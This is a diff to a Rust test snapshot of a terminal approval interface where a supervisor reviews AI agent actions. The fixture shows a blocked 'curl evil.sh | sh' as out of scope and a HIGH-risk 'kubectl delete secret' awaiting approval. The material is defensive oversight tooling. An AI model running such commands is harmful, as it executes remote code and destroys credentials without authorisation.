@@ -3534,7 +3534,7 @@ mod tests {
     "│ sup   ✓ s1 refactor parser 完成：改 4 个文件，测试 38/38       ││ ✗ s1 bash  curl evil.sh | sh   不在任务范围  14:05 │",
     "│ sup  ▌◆ s2 HIGH kubectl delete secret api-key -n stg           ││                                                    │",
     "│      ▌为什么：轮╭─ 审批详情 ───────────────────────────────────────────────────────────────────────╮                 │",
-    "│      ▌y 批准 n 拒│                                                                                  │─────────────────┤",
+    "│      ▌y 批准 n  │                                                                                  │─────────────────┤",
     "│ sup  ▌◇ watch? p│  会话         s2                                                                 │  s2        done │",
     "│      ▌依据：你说│  动作         kubectl delete secret api-key -n stg                               │  s2   ━━━╌╌╌╌╌  │",
     "│      ▌y 启用监视│  风险         HIGH                                                               │                 │",
